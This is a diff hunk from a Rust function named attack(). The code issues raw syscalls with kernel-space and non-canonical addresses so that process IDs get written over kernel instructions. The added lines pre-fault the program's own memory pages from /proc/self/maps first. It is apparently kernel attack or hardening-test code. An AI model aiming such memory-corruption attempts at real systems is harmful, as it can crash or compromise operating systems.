@@ -355,6 +355,14 @@ fn attack() {
     macro_rules! call { ($n:expr $(, $a:expr)*) => { unsafe { syscall($n $(, $a as u64)*) } } }
     const KERNEL: u64 = 0xFFFF_FFFF_8000_0000;
     const NOWHERE: u64 = 1 << 60; // not an address at all; the processor itself objects
+    // All of this program into memory now. Some steps below leave none, and a page of its own code that isn't there yet would
+    // end it without a word. Which page that is moves with every change to the program.
+    for line in fs::read_to_string("/proc/self/maps").unwrap().lines() {
+        let (range, rest) = line.split_once(' ').unwrap();
+        let (from, to) = range.split_once('-').unwrap();
+        let [from, to] = [from, to].map(|a| u64::from_str_radix(a, 16).unwrap());
+        if rest.starts_with('r') && !line.ends_with("[stack]") { for at in (from..to).step_by(4096) { unsafe { std::ptr::read_volatile(at as *const u8) }; } }
+    }
     // New processes that want their number written all over the kernel's own instructions.
     for at in (KERNEL..KERNEL + (1 << 20)).step_by(128) {
         let mut pid: i64 = 56;
